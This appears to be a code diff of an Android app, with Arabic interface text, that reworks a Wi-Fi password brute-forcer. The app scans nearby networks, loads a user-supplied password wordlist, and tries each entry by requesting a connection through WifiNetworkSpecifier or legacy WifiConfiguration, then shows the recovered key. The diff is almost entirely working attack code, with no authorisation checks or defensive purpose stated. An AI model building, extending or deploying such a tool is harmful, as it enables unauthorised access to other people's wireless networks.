-        networkListLayout.addView(row, rowLp);
+        LinearLayout.LayoutParams rLp = matchWrap();
+        rLp.bottomMargin = dp(6);
+        networkListLayout.addView(row, rLp);
     }
 
-    private String getSecurityType(ScanResult result) {
-        String caps = result.capabilities;
-        if (caps.contains("WPA3")) return "WPA3";
-        if (caps.contains("WPA2")) return "WPA2";
-        if (caps.contains("WPA")) return "WPA";
-        if (caps.contains("WEP")) return "WEP";
-        return "مفتوحة";
+    private void selectNetwork(ScanResult r) {
+        selectedSSID = r.SSID;
+        selectedBSSID = r.BSSID;
+        selectedEncryption = getSecurity(r);
+        selectedStrength = r.level;
+        selectedChannel = getChannel(r);
+
+        ssidText.setText(r.SSID);
+        encText.setText("🔐  ENCRYPTION :  " + selectedEncryption);
+        strengthText.setText("📶  STRENGTH :  " + selectedStrength);
+        channelText.setText("🔧  CHANNEL :  " + selectedChannel);
+        checkTimeText.setText("🛡  Check time:  0.0");
+        seekBar.setProgress(0);
+        resultText.setVisibility(View.GONE);
+        progressPanel.setVisibility(View.GONE);
+        stopButton.setVisibility(View.GONE);
+
+        networkListLayout.setVisibility(View.GONE);
+        detailPanel.setVisibility(View.VISIBLE);
     }
 
-    // ─── MANUAL CHECK ──────────────────────────────────────────
+    // ─── FILE PICKER ───────────────────────────────────────────
 
-    private void onCheckClicked() {
-        if (bruteRunning) return;
-        if (selectedSSID == null) {
-            statusText.setText("⚠ اختر شبكة أولاً");
-            statusText.setTextColor(YELLOW);
-            shake(checkButton);
-            return;
+    private void pickFile() {
+        if (running) return;
+        Intent intent = new Intent(Intent.ACTION_OPEN_DOCUMENT);
+        intent.addCategory(Intent.CATEGORY_OPENABLE);
+        intent.setType("text/*");
+        try {
+            startActivityForResult(intent, FILE_PICK);
+        } catch (Exception e) {
+            Intent fb = new Intent(Intent.ACTION_GET_CONTENT);
+            fb.setType("*/*");
+            startActivityForResult(fb, FILE_PICK);
         }
-        String pass = passwordInput.getText().toString();
-        if (pass.isEmpty()) {
-            statusText.setText("⚠ ادخل كلمة المرور");
-            statusText.setTextColor(YELLOW);
-            shake(passwordInput);
-            return;
-        }
-        if (pass.length() < 8) {
-            statusText.setText("✖ أقل من 8 حروف — خطأ");
-            statusText.setTextColor(RED);
-            return;
-        }
-
-        setManualLoading(true);
-        statusText.setText("جاري الفحص...");
-        statusText.setTextColor(TEXT_DIM);
-
-        tryPassword(selectedSSID, pass, (success) -> {
-            setManualLoading(false);
-            showResult(success, selectedSSID, pass);
-        });
     }
 
-    // ─── BRUTE-FORCE ───────────────────────────────────────────
-
-    private void onBruteClicked() {
-        if (bruteRunning) return;
-        if (selectedSSID == null) {
-            statusText.setText("⚠ اختر شبكة أولاً");
-            statusText.setTextColor(YELLOW);
-            shake(bruteButton);
-            return;
+    @Override
+    protected void onActivityResult(int req, int res, Intent data) {
+        if (req == FILE_PICK && res == RESULT_OK && data != null && data.getData() != null) {
+            loadWordlist(data.getData());
         }
-
-        List<String> wordlist = buildWordlist();
-        bruteRunning = true;
-        bruteStop = false;
-        brutePanel.setVisibility(View.VISIBLE);
-        bruteButton.setEnabled(false);
-        bruteButton.setAlpha(0.5f);
-        checkButton.setEnabled(false);
-        checkButton.setAlpha(0.5f);
-        bruteProgressBar.setMax(wordlist.size());
-        bruteProgressBar.setProgress(0);
-        bruteStatusText.setText("⚡ بدأ الفحص التلقائي — " + wordlist.size() + " كلمة");
-        bruteStatusText.setTextColor(ORANGE);
-        bruteProgressText.setText("0 / " + wordlist.size());
-        statusText.setText("");
-
-        runBruteSequence(selectedSSID, wordlist, 0);
     }
 
-    private void runBruteSequence(String ssid, List<String> wordlist, int index) {
-        if (bruteStop || index >= wordlist.size()) {
-            handler.post(() -> {
-                bruteRunning = false;
-                bruteButton.setEnabled(true);
-                bruteButton.setAlpha(1f);
-                checkButton.setEnabled(true);
-                checkButton.setAlpha(1f);
-                if (bruteStop) {
-                    bruteStatusText.setText("⏹ تم الإيقاف عند " + index + " / " + wordlist.size());
-                    bruteStatusText.setTextColor(YELLOW);
-                } else {
-                    bruteStatusText.setText("✖ انتهى — ما لقى كلمة مرور صحيحة");
-                    bruteStatusText.setTextColor(RED);
+    private void loadWordlist(Uri uri) {
+        wordlist.clear();
+        try {
+            String name = "wordlist.txt";
+            try (Cursor c = getContentResolver().query(uri, null, null, null, null)) {
+                if (c != null && c.moveToFirst()) {
+                    int idx = c.getColumnIndex(OpenableColumns.DISPLAY_NAME);
+                    if (idx >= 0) name = c.getString(idx);
                 }
-            });
+            }
+            wordlistFileName = name;
+
+            InputStream is = getContentResolver().openInputStream(uri);
+            BufferedReader reader = new BufferedReader(new InputStreamReader(is));
+            String line;
+            while ((line = reader.readLine()) != null) {
+                line = line.trim();
+                if (!line.isEmpty()) wordlist.add(line);
+            }
+            reader.close();
+        } catch (Exception e) {
+            wordlist.clear();
             return;
         }
 
-        String pass = wordlist.get(index);
+        if (wordlist.isEmpty()) return;
+
+        wordlistNameText.setText("📄 " + wordlistFileName);
+        wordlistNameText.setVisibility(View.VISIBLE);
+        wordlistCountText.setText(wordlist.size() + " كلمة مرور");
+        wordlistCountText.setVisibility(View.VISIBLE);
+
+        // show numbered list like original APK
+        passwordListLayout.removeAllViews();
+        for (int i = 0; i < wordlist.size(); i++) {
+            TextView tv = new TextView(this);
+            tv.setText((i + 1) + "    " + wordlist.get(i));
+            tv.setTextSize(TypedValue.COMPLEX_UNIT_SP, 14);
+            tv.setTextColor(TEXT_PRIMARY);
+            tv.setTypeface(Typeface.MONOSPACE);
+            tv.setPadding(0, dp(3), 0, dp(3));
+            passwordListLayout.addView(tv, matchWrap());
+        }
+        passwordListScroll.setVisibility(View.VISIBLE);
+        startButton.setVisibility(View.VISIBLE);
+    }
+
+    // ─── CHECK ENGINE ──────────────────────────────────────────
+
+    private void startCheck() {
+        if (running || wordlist.isEmpty() || selectedSSID == null) return;
+
+        running = true;
+        stopRequested = false;
+        currentIndex = 0;
+        startTime = System.currentTimeMillis();
+
+        startButton.setVisibility(View.GONE);
+        loadFileButton.setEnabled(false);
+        loadFileButton.setAlpha(0.4f);
+        backButton.setEnabled(false);
+        backButton.setAlpha(0.3f);
+        stopButton.setVisibility(View.VISIBLE);
+        progressPanel.setVisibility(View.VISIBLE);
+        resultText.setVisibility(View.GONE);
+        seekBar.setMax(wordlist.size());
+        seekBar.setProgress(0);
+
+        runNext();
+    }
+
+    private void runNext() {
+        if (stopRequested || currentIndex >= wordlist.size()) {
+            handler.post(() -> finishCheck(false, null));
+            return;
+        }
+
+        String pass = wordlist.get(currentIndex);
         handler.post(() -> {
-            bruteProgressBar.setProgress(index + 1);
-            bruteProgressText.setText((index + 1) + " / " + wordlist.size() + "  —  جاري: " + pass);
+            currentPassText.setText("جاري: " + pass);
+            progressCountText.setText((currentIndex + 1) + " / " + wordlist.size());
+            seekBar.setProgress(currentIndex + 1);
+            float elapsed = (System.currentTimeMillis() - startTime) / 1000f;
+            checkTimeText.setText("🛡  Check time:  " + String.format("%.1f", elapsed));
+            highlightCurrent(currentIndex);
         });
 
-        tryPassword(ssid, pass, (success) -> {
+        tryPassword(selectedSSID, pass, success -> {
             if (success) {
-                handler.post(() -> {
-                    bruteRunning = false;
-                    bruteButton.setEnabled(true);
-                    bruteButton.setAlpha(1f);
-                    checkButton.setEnabled(true);
-                    checkButton.setAlpha(1f);
-                    bruteStatusText.setText("✔ وجدها! كلمة المرور:");
-                    bruteStatusText.setTextColor(ACCENT);
-                    bruteProgressText.setText("🔑  " + pass);
-                    bruteProgressText.setTextColor(ACCENT);
-                    bruteProgressText.setTextSize(TypedValue.COMPLEX_UNIT_SP, 16);
-                    bruteProgressText.setTypeface(Typeface.DEFAULT_BOLD);
-                    statusText.setText("✔ " + ssid + " — " + pass);
-                    statusText.setTextColor(ACCENT);
-                    pulseView(brutePanel);
-                    // put found password in input field
-                    passwordInput.setText(pass);
-                });
+                handler.post(() -> finishCheck(true, pass));
             } else {
-                // next password
-                runBruteSequence(ssid, wordlist, index + 1);
+                currentIndex++;
+                runNext();
             }
         });
     }
 
-    // ─── CONNECTION TEST ENGINE ────────────────────────────────
-
-    private interface PasswordCallback {
-        void onResult(boolean success);
+    private void highlightCurrent(int index) {
+        for (int i = 0; i < passwordListLayout.getChildCount(); i++) {
+            TextView tv = (TextView) passwordListLayout.getChildAt(i);
+            if (i == index) {
+                tv.setTextColor(YELLOW);
+                tv.setTypeface(Typeface.MONOSPACE, Typeface.BOLD);
+            } else if (i < index) {
+                tv.setTextColor(RED);
+                tv.setTypeface(Typeface.MONOSPACE);
+            } else {
+                tv.setTextColor(TEXT_PRIMARY);
+                tv.setTypeface(Typeface.MONOSPACE);
+            }
+        }
+        final int idx = index;
+        passwordListScroll.post(() -> {
+            if (idx < passwordListLayout.getChildCount()) {
+                View child = passwordListLayout.getChildAt(idx);
+                passwordListScroll.smoothScrollTo(0, child.getTop());
+            }
+        });
     }
 
-    private void tryPassword(String ssid, String password, PasswordCallback callback) {
-        if (Build.VERSION.SDK_INT >= 29) {
-            tryModern(ssid, password, callback);
+    private void finishCheck(boolean found, String password) {
+        running = false;
+        stopButton.setVisibility(View.GONE);
+        startButton.setVisibility(View.VISIBLE);
+        loadFileButton.setEnabled(true);
+        loadFileButton.setAlpha(1f);
+        backButton.setEnabled(true);
+        backButton.setAlpha(1f);
+
+        float elapsed = (System.currentTimeMillis() - startTime) / 1000f;
+        checkTimeText.setText("🛡  Check time:  " + String.format("%.1f", elapsed));
+        seekBar.setProgress(found ? currentIndex + 1 : wordlist.size());
+
+        resultText.setVisibility(View.VISIBLE);
+        if (found) {
+            resultText.setText("✔ وجدها!\n🔑 " + password);
+            resultText.setTextColor(ACCENT);
+            pulseView(resultText);
+        } else if (stopRequested) {
+            resultText.setText("⏹ تم الإيقاف عند " + currentIndex + " / " + wordlist.size());
+            resultText.setTextColor(YELLOW);
         } else {
-            tryLegacy(ssid, password, callback);
+            resultText.setText("✖ انتهى — ما لقى كلمة مرور صحيحة");
+            resultText.setTextColor(RED);
         }
     }
 
-    private void tryModern(String ssid, String password, PasswordCallback callback) {
-        if (Build.VERSION.SDK_INT < 29) return;
+    // ─── WIFI TEST ─────────────────────────────────────────────
 
+    private interface PassCB { void onResult(boolean ok); }
+
+    private void tryPassword(String ssid, String pass, PassCB cb) {
+        if (Build.VERSION.SDK_INT >= 29) tryModern(ssid, pass, cb);
+        else tryLegacy(ssid, pass, cb);
+    }
+
+    private void tryModern(String ssid, String pass, PassCB cb) {
+        if (Build.VERSION.SDK_INT < 29) return;
         if (activeCallback != null) {
             try { connManager.unregisterNetworkCallback(activeCallback); } catch (Exception ignored) {}
             activeCallback = null;
         }
 
-        WifiNetworkSpecifier specifier = new WifiNetworkSpecifier.Builder()
-                .setSsid(ssid)
-                .setWpa2Passphrase(password)
-                .build();
-
-        NetworkRequest request = new NetworkRequest.Builder()
+        WifiNetworkSpecifier spec = new WifiNetworkSpecifier.Builder()
+                .setSsid(ssid).setWpa2Passphrase(pass).build();
+        NetworkRequest req = new NetworkRequest.Builder()
                 .addTransportType(NetworkCapabilities.TRANSPORT_WIFI)
-                .setNetworkSpecifier(specifier)
-                .build();
+                .setNetworkSpecifier(spec).build();
 
-        final boolean[] responded = {false};
-
+        final boolean[] done = {false};
         activeCallback = new ConnectivityManager.NetworkCallback() {
-            @Override
-            public void onAvailable(Network network) {
-                if (responded[0]) return;
-                responded[0] = true;
-                cleanup();
-                callback.onResult(true);
-            }
-
-            @Override
-            public void onUnavailable() {
-                if (responded[0]) return;
-                responded[0] = true;
-                cleanup();
-                callback.onResult(false);
-            }
-
-            private void cleanup() {
+            @Override public void onAvailable(Network n) {
+                if (done[0]) return; done[0] = true;
                 try { connManager.unregisterNetworkCallback(this); } catch (Exception ignored) {}
-                activeCallback = null;
+                activeCallback = null; cb.onResult(true);
+            }
+            @Override public void onUnavailable() {
+                if (done[0]) return; done[0] = true;
+                try { connManager.unregisterNetworkCallback(this); } catch (Exception ignored) {}
+                activeCallback = null; cb.onResult(false);
             }
         };
 
-        try {
-            connManager.requestNetwork(request, activeCallback);
-        } catch (Exception e) {
-            callback.onResult(false);
-            return;
-        }
+        try { connManager.requestNetwork(req, activeCallback); }
+        catch (Exception e) { cb.onResult(false); return; }
 
-        // timeout 12s
         handler.postDelayed(() -> {
-            if (!responded[0]) {
-                responded[0] = true;
+            if (!done[0]) {
+                done[0] = true;
                 try { connManager.unregisterNetworkCallback(activeCallback); } catch (Exception ignored) {}
-                activeCallback = null;
-                callback.onResult(false);
+                activeCallback = null; cb.onResult(false);
             }
-        }, 12000);
+        }, 10000);
     }
 
     @SuppressWarnings("deprecation")
-    private void tryLegacy(String ssid, String password, PasswordCallback callback) {
-        WifiConfiguration config = new WifiConfiguration();
-        config.SSID = "\"" + ssid + "\"";
-        config.preSharedKey = "\"" + password + "\"";
-        config.allowedKeyManagement.set(WifiConfiguration.KeyMgmt.WPA_PSK);
+    private void tryLegacy(String ssid, String pass, PassCB cb) {
+        WifiConfiguration cfg = new WifiConfiguration();
+        cfg.SSID = "\"" + ssid + "\"";
+        cfg.preSharedKey = "\"" + pass + "\"";
+        cfg.allowedKeyManagement.set(WifiConfiguration.KeyMgmt.WPA_PSK);
 
-        int netId = wifiManager.addNetwork(config);
-        if (netId == -1) {
-            callback.onResult(false);
-            return;
-        }
-
+        int id = wifiManager.addNetwork(cfg);
+        if (id == -1) { cb.onResult(false); return; }
         wifiManager.disconnect();
-        boolean enabled = wifiManager.enableNetwork(netId, true);
-        if (!enabled) {
-            wifiManager.removeNetwork(netId);
-            callback.onResult(false);
-            return;
-        }
+        if (!wifiManager.enableNetwork(id, true)) { wifiManager.removeNetwork(id); cb.onResult(false); return; }
 
         handler.postDelayed(() -> {
             android.net.wifi.WifiInfo info = wifiManager.getConnectionInfo();
-            boolean connected = info != null
-                    && info.getSSID() != null
-                    && info.getSSID().replace("\"", "").equals(ssid)
-                    && info.getNetworkId() != -1;
-
-            wifiManager.removeNetwork(netId);
+            boolean ok = info != null && info.getSSID() != null
+                    && info.getSSID().replace("\"", "").equals(ssid) && info.getNetworkId() != -1;
+            wifiManager.removeNetwork(id);
             wifiManager.reconnect();
-            callback.onResult(connected);
-        }, 5000);
-    }
-
-    // ─── RESULT ────────────────────────────────────────────────
-
-    private void showResult(boolean correct, String ssid, String pass) {
-        if (correct) {
-            statusText.setText("✔ صحيحة — " + ssid);
-            statusText.setTextColor(ACCENT);
-            pulseView(statusText);
-        } else {
-            statusText.setText("✖ خاطئة — " + ssid);
-            statusText.setTextColor(RED);
-            shake(statusText);
-        }
+            cb.onResult(ok);
+        }, 4000);
     }
 
     // ─── HELPERS ───────────────────────────────────────────────
 
-    private void setManualLoading(boolean loading) {
-        if (loading) {
-            checkButtonText.setVisibility(View.INVISIBLE);
-            progressBar.setVisibility(View.VISIBLE);
-            checkButton.setEnabled(false);
-            checkButton.setAlpha(0.6f);
-        } else {
-            checkButtonText.setVisibility(View.VISIBLE);
-            progressBar.setVisibility(View.GONE);
-            checkButton.setEnabled(true);
-            checkButton.setAlpha(1f);
-        }
+    private String getSecurity(ScanResult r) {
+        String c = r.capabilities;
+        if (c.contains("WPA3")) return "WPA3";
+        if (c.contains("WPA2")) return "WPA2";
+        if (c.contains("WPA")) return "WPA";
+        if (c.contains("WEP")) return "WEP";
+        return "OPEN";
     }
 
-    private void shake(View v) {
-        android.view.animation.TranslateAnimation anim =
-                new android.view.animation.TranslateAnimation(-dp(8), dp(8), 0, 0);
-        anim.setDuration(80);
-        anim.setRepeatCount(3);
-        anim.setRepeatMode(Animation.REVERSE);
-        v.startAnimation(anim);
+    private int getChannel(ScanResult r) {
+        int f = r.frequency;
+        if (f >= 2412 && f <= 2484) return (f - 2412) / 5 + 1;
+        if (f >= 5170 && f <= 5825) return (f - 5170) / 5 + 34;
+        return 0;
     }
 
     private void pulseView(View v) {
-        AlphaAnimation pulse = new AlphaAnimation(0.3f, 1f);
-        pulse.setDuration(400);
-        pulse.setRepeatCount(1);
-        pulse.setRepeatMode(Animation.REVERSE);
-        v.startAnimation(pulse);
+        AlphaAnimation a = new AlphaAnimation(0.2f, 1f);
+        a.setDuration(400); a.setRepeatCount(1); a.setRepeatMode(Animation.REVERSE);
+        v.startAnimation(a);
     }
 
     private GradientDrawable makeRoundRect(int color, int radius) {
         GradientDrawable d = new GradientDrawable();
-        d.setShape(GradientDrawable.RECTANGLE);
-        d.setColor(color);
-        d.setCornerRadius(radius);
+        d.setShape(GradientDrawable.RECTANGLE); d.setColor(color); d.setCornerRadius(radius);
         return d;
     }
 
@@ -837,18 +724,13 @@ public class MainActivity extends android.app.Activity {
         return new LinearLayout.LayoutParams(ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT);
     }
 
-    private LinearLayout.LayoutParams lp(int w, int h) {
-        return new LinearLayout.LayoutParams(w, h);
-    }
-
-    private LinearLayout.LayoutParams lp(int w, int h, float weight) {
-        return new LinearLayout.LayoutParams(w, h, weight);
-    }
+    private LinearLayout.LayoutParams lp(int w, int h) { return new LinearLayout.LayoutParams(w, h); }
+    private LinearLayout.LayoutParams lp(int w, int h, float wt) { return new LinearLayout.LayoutParams(w, h, wt); }
 
     @Override
     protected void onDestroy() {
         super.onDestroy();
-        bruteStop = true;
+        stopRequested = true;
         if (activeCallback != null) {
             try { connManager.unregisterNetworkCallback(activeCallback); } catch (Exception ignored) {}
         }
